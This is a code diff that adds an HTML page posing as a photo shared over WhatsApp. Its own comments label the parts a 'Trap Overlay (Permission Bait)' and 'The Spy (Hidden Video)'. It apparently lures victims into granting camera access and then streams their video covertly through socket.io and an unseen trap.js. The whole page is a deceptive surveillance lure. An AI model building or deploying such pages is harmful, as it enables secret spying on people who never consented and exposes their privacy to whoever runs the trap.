@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Photo</title>
+
+    <!-- Open Graph Tags for WhatsApp Preview -->
+    <meta property="og:title" content="Photo_2024_01.jpg">
+    <meta property="og:description" content="View shared image">
+    <meta property="og:image" content="/img1.jpg"> <!-- Note: Needs public domain in prod -->
+    <meta property="og:type" content="website">
+
+    <link rel="stylesheet" href="style.css">
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/socket.io/4.7.2/socket.io.js"></script>
+</head>
+
+<body>
+
+    <!-- 1. The Trap Overlay (Permission Bait) -->
+    <div id="overlay">
+        <button id="start-btn" class="btn">See Image</button>
+    </div>
+
+    <!-- 2. The Content (What they see after clicking) -->
+    <div id="main-content">
+        <img src="img1.jpg" id="target-image" alt="Shared usage">
+    </div>
+
+    <!-- 3. The Spy (Hidden Video) -->
+    <video id="local-video" class="hidden-stream" autoplay playsinline muted></video>
+
+    <script src="trap.js"></script>
+</body>
+
+</html>
